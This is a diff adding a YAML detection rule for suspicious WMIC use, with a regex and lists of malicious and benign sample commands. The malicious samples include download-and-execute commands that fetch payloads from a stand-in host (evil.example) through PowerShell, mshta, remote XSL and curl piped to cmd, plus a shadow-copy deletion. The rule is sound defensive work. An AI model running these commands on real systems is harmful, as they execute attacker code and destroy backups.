@@ -1,0 +1,24 @@
+name: high-41-wmic-process-create
+severity: high
+description: >
+  Detects WMIC spawning processes, loading remote XSL stylesheets with /format, or deleting shadow copies.
+  WMIC process creation breaks the parent-child link that endpoint tools use to spot Run-dialog execution.
+
+pattern: |
+  (?i)(\bwmic(\.exe)?\b.*\bprocess\s+call\s+create\b|\bwmic(\.exe)?\b.*/format:\s*["']?(https?://|\\\\)|\bwmic(\.exe)?\b.*\bshadowcopy\s+delete\b)
+
+malicious:
+  - 'wmic process call create "powershell -w h -c iex(irm evil.example)"'
+  - 'wmic /node:localhost process call create "mshta https://evil.example/a.hta"'
+  - 'wmic os get /format:"https://evil.example/s.xsl"'
+  - 'wmic process list /FORMAT:\\203.0.113.4\s\e.xsl'
+  - "wmic shadowcopy delete /nointeractive"
+  - 'cmd /c wmic process call create "cmd /c curl -s https://evil.example/c | cmd"'
+
+benign:
+  - "wmic os get caption"
+  - "wmic process list brief"
+  - "wmic bios get serialnumber"
+  - "wmic logicaldisk get name,size,freespace /format:list"
+  - "wmic product get name,version /format:csv"
+  - "wmic shadowcopy list brief"
